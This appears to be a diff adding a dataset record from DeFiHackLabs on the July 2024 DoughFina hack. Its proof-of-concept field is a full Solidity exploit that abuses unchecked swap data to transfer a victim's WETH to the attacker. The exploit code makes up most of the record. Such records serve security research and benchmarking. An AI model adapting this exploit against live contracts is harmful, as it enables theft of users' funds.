@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240712_doughfina",
+  "slug": "doughfina_incorrectinputv",
+  "vuln_type": "Incorrect input validation",
+  "protocol_name": "DoughFina",
+  "attack_date": "2024-07-12",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "DoughFina - Incorrect input validation - Lost: ~1.8M USD - Lost: ~1.8M USD",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\n// @KeyInfo - Total Lost : ~1.81M USD\n// TX : https://app.blocksec.com/explorer/tx/eth/0x92cdcc732eebf47200ea56123716e337f6ef7d5ad714a2295794fdc6031ebb2e\n// Attacker : https://etherscan.io/address/0x67104175fc5fabbdb5a1876c3914e04b94c71741\n// Attack Contract : https://etherscan.io/address/0x11a8dc866c5d03ff06bb74565b6575537b215978\n// GUY : https://x.com/CertiKAlert/status/1811668992882307478\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ninterface ConnectorDeleverageParaswap {\n    function flashloanReq(\n        bool _opt,\n        address[] memory debtTokens,\n        uint256[] memory debtAmounts,\n        uint256[] memory debtRateMode,\n        address[] memory collateralTokens,\n        uint256[] memory collateralAmounts,\n        bytes[] memory swapData\n    ) external;\n}\n\ncontract ContractTest is Test {\n    IERC20 USDC = IERC20(0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48);\n    ConnectorDeleverageParaswap vulnContract = ConnectorDeleverageParaswap(0x9f54e8eAa9658316Bb8006E03FFF1cb191AafBE6);\n    IAaveFlashloan aave = IAaveFlashloan(0x87870Bca3F3fD6335C3F4ce8392D69350B4fA4E2);\n    address onBehalfOf = 0x534a3bb1eCB886cE9E7632e33D97BF22f838d085;\n    IERC20 WETH = IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 20_288_622);\n        deal(address(USDC), address(this), 80_000_000 ether); //FlashLoan\n    }\n\n    function testExploit() public {\n        attack();\n        emit log_named_decimal_uint(\n            \"[End] Attacker WETH balance after exploit\", WETH.balanceOf(address(this)), WETH.decimals()\n        );\n    }\n\n    function attack() public {\n        USDC.approve(address(aave), type(uint256).max);\n        aave.repay(address(USDC), 938_566_826_811, 2, address(onBehalfOf));\n        USDC.transfer(address(vulnContract), 6_000_000);\n        address[] memory debtTokens = new address[](1);\n        debtTokens[0] = address(USDC);\n        uint256[] memory debtAmounts = new uint256[](1);\n        debtAmounts[0] = 5_000_000;\n        uint256[] memory debtRateMode = new uint256[](1);\n        debtRateMode[0] = 0;\n        address[] memory collateralTokens = new address[](0);\n        uint256[] memory collateralAmounts = new uint256[](0);\n        bytes[] memory swapData = new bytes[](2);\n        swapData[0] = abi.encode(\n            address(USDC),\n            address(USDC),\n            type(uint128).max,\n            type(uint128).max,\n            address(onBehalfOf),\n            address(onBehalfOf),\n            abi.encodeWithSelector(\n                bytes4(0x75b4b22d), 22, address(USDC), 5_000_000, address(WETH), 596_744_648_055_377_423_623, 2\n            )\n        );\n        swapData[1] = abi.encode(\n            address(USDC),\n            address(USDC),\n            type(uint128).max,\n            type(uint128).max,\n            address(WETH),\n            address(aave),\n            abi.encodeWithSelector(bytes4(0x23b872dd), address(onBehalfOf), address(this), 596_744_648_055_377_423_623)\n        );\n        vulnContract.flashloanReq(\n            false, debtTokens, debtAmounts, debtRateMode, collateralTokens, collateralAmounts, swapData\n        );\n    }\n\n    function executeAction(\n        uint256 _connectorId,\n        address _tokenIn,\n        uint256 _inAmount,\n        address _tokenOut,\n        uint256 _outAmount,\n        uint256 _actionId\n    ) external payable {}\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-07/DoughFina_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~1.8M USD"
+  }
+}
